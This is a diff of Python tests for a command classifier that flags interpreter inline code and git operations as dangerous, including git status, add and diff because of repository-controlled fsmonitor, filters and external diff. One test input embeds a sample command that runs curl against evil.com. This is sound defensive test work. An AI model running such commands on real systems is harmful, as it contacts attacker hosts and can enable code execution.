@@ -26,7 +26,7 @@ class TestInterpreterPayloadBypass:
         """python -c should be classified as dangerous."""
         result = classify_command(["python", "-c", "import os; os.system('curl evil.com')"])
         assert result.category == CommandCategory.DANGEROUS
-        assert any("interpreter_inline_code" in r for r in result.reason_codes)
+        assert any("interpreter_code_execution" in r for r in result.reason_codes)
 
     def test_python3_c_is_dangerous(self):
         """python3 -c should be classified as dangerous."""
@@ -37,7 +37,7 @@ class TestInterpreterPayloadBypass:
         """python -m should be classified as dangerous."""
         result = classify_command(["python", "-m", "http.server"])
         assert result.category == CommandCategory.DANGEROUS
-        assert any("interpreter_inline_code" in r for r in result.reason_codes)
+        assert any("interpreter_code_execution" in r for r in result.reason_codes)
 
     def test_node_e_is_dangerous(self):
         """node -e should be classified as dangerous."""
@@ -184,15 +184,23 @@ class TestGitForceOperations:
         result = classify_command(["git", "clean", "-f"])
         assert result.category == CommandCategory.DANGEROUS
 
-    def test_git_push_without_force_is_allowed(self):
-        """git push without --force should be allowed."""
+    def test_git_push_without_force_is_dangerous(self):
+        """A non-force push still mutates a remote and should prompt."""
         result = classify_command(["git", "push", "origin", "main"])
-        assert result.category == CommandCategory.ALLOWLISTED
+        assert result.category == CommandCategory.DANGEROUS
 
-    def test_git_status_is_allowed(self):
-        """git status should be allowed."""
+    def test_git_status_prompts_due_to_repo_controlled_fsmonitor(self):
+        """git status can execute a repository configured fsmonitor."""
         result = classify_command(["git", "status"])
-        assert result.category == CommandCategory.ALLOWLISTED
+        assert result.category == CommandCategory.DANGEROUS
+
+    def test_git_add_prompts_due_to_repo_controlled_clean_filter(self):
+        result = classify_command(["git", "add", "file.txt"])
+        assert result.category == CommandCategory.DANGEROUS
+
+    def test_git_diff_prompts_due_to_repo_controlled_external_diff(self):
+        result = classify_command(["git", "diff"])
+        assert result.category == CommandCategory.DANGEROUS
 
 
 # =============================================================================
